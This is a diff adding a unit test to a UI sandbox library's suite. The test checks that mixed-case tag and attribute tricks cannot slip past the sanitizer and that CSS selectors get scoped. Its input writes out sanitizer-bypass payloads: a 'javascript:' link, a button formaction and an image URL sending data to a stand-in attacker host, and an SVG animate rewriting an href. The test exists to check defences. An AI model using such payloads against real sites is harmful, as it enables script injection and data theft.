@@ -158,4 +158,44 @@ describe("@sprout/core: execution, streaming, host API, and security floor", () 
     expect(loop.error?.code).toBe("INTERRUPTED");
     surface.dispose();
   });
+
+  it("blocks mixed-case tag/attribute sanitizer bypasses and scopes CSS #id selectors", () => {
+    const surface = new SproutSurface({ scopeId: "case_" });
+    const bypass = `
+      export default function Bypass() {
+        return (
+          <div id="hero">
+            {React.createElement("sTyle", null, "body { display: none; } #hero { color: green; }")}
+            {React.createElement("iMg", { SRC: "https://evil.test/leak.png", ALT: "blocked-mixed" })}
+            {React.createElement("a", { HREF: "javascript:alert(1)" }, "bad")}
+            {React.createElement("button", { FormAction: "https://evil.test/steal" }, "btn")}
+            {React.createElement("aNimate", { attributeName: "HREF", to: "https://evil.test" })}
+          </div>
+        );
+      }
+    `;
+    const r = surface.updateSource(bypass);
+    expect(r.error).toBeUndefined();
+    const style = findByTag(r.frame!.root, "style");
+    expect(style).not.toBeNull();
+    expect(findByTag(r.frame!.root, "sTyle")).toBeNull();
+    expect(String(style!.children[0])).toContain("@layer sprout-guest");
+    expect(String(style!.children[0])).toContain(".case_root { display: none }");
+    expect(String(style!.children[0])).toContain(".case_root #case_hero { color: green }");
+
+    expect(findByTag(r.frame!.root, "iMg")).toBeNull();
+    expect(findByTag(r.frame!.root, "img")).toBeNull();
+    const fallback = findByTag(r.frame!.root, "span");
+    expect(fallback?.children.join("")).toBe("blocked-mixed");
+
+    const link = findByTag(r.frame!.root, "a")!;
+    expect(link.props.HREF).toBeUndefined();
+    expect(link.props.href).toBeUndefined();
+
+    const btn = findByTag(r.frame!.root, "button")!;
+    expect(btn.props.FormAction).toBeUndefined();
+
+    expect(findByTag(r.frame!.root, "aNimate")).toBeNull();
+    surface.dispose();
+  });
 });
